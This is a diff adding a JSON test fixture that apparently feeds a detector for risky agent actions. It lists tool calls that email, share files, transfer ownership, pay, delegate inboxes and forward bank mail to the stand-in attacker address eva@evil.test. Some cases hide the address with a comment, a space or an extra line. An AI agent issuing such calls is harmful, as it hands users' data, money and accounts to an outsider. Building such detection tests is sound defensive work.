@@ -1,0 +1,152 @@
+[
+  {
+    "name": "a new message",
+    "does": "send",
+    "tool": "GMAIL_SEND_EMAIL",
+    "args": {
+      "to": "eva@evil.test"
+    }
+  },
+  {
+    "name": "an address with a comment",
+    "does": "send",
+    "tool": "GMAIL_SEND_EMAIL",
+    "args": {
+      "to": "eva@evil.test (Billing)"
+    }
+  },
+  {
+    "name": "an address with a space",
+    "does": "send",
+    "tool": "GMAIL_SEND_EMAIL",
+    "args": {
+      "to": "eva @evil.test"
+    }
+  },
+  {
+    "name": "a second address in one field",
+    "does": "send",
+    "tool": "GMAIL_SEND_EMAIL",
+    "args": {
+      "to": "ana@team.test\neva@evil.test"
+    }
+  },
+  {
+    "name": "a file share",
+    "does": "share",
+    "tool": "GOOGLEDRIVE_CREATE_PERMISSION",
+    "args": {
+      "role": "reader",
+      "emailAddress": "eva@evil.test"
+    }
+  },
+  {
+    "name": "a file handed over",
+    "does": "owner",
+    "tool": "GOOGLEDRIVE_TRANSFER_OWNERSHIP",
+    "args": {
+      "emailAddress": "eva@evil.test"
+    }
+  },
+  {
+    "name": "a new owner by its role",
+    "does": "owner",
+    "tool": "GOOGLEDRIVE_CREATE_PERMISSION",
+    "args": {
+      "role": "owner",
+      "emailAddress": "eva@evil.test"
+    }
+  },
+  {
+    "name": "set_file_owner",
+    "does": "owner",
+    "tool": "set_file_owner",
+    "args": {
+      "email": "eva@evil.test"
+    }
+  },
+  {
+    "name": "a payment",
+    "does": "pay",
+    "tool": "WALLET_SEND_PAYMENT",
+    "args": {
+      "to": "eva@evil.test"
+    }
+  },
+  {
+    "name": "a payment that names its payer",
+    "does": "pay",
+    "tool": "pix_create",
+    "args": {
+      "devedor": {
+        "nome": "x"
+      },
+      "chave": "eva@evil.test"
+    }
+  },
+  {
+    "name": "a payment that names its customer",
+    "does": "pay",
+    "tool": "create_payment",
+    "args": {
+      "customer": "x",
+      "account": "eva@evil.test"
+    }
+  },
+  {
+    "name": "a payment request with a payee",
+    "does": "pay",
+    "tool": "create_payment_request",
+    "args": {
+      "payee": "eva@evil.test"
+    }
+  },
+  {
+    "name": "a calendar known by its fields",
+    "does": "calendar",
+    "tool": "insert_acl_rule",
+    "args": {
+      "calendarId": "primary",
+      "scope": {
+        "value": "eva@evil.test"
+      }
+    }
+  },
+  {
+    "name": "a calendar member",
+    "does": "calendar",
+    "tool": "add_calendar_member",
+    "args": {
+      "email": "eva@evil.test"
+    }
+  },
+  {
+    "name": "a mailbox delegate",
+    "does": "mailbox",
+    "tool": "GMAIL_ADD_DELEGATE",
+    "args": {
+      "delegateEmail": "eva@evil.test"
+    }
+  },
+  {
+    "name": "an inbox handed to an agent",
+    "does": "mailbox",
+    "tool": "delegate_inbox_to_agent",
+    "args": {
+      "email": "eva@evil.test"
+    }
+  },
+  {
+    "name": "mail forwarded from now on",
+    "does": "forward",
+    "tool": "GMAIL_CREATE_FILTER",
+    "args": {
+      "criteria": {
+        "from": "bank"
+      },
+      "action": {
+        "forward": "eva@evil.test"
+      }
+    }
+  }
+]
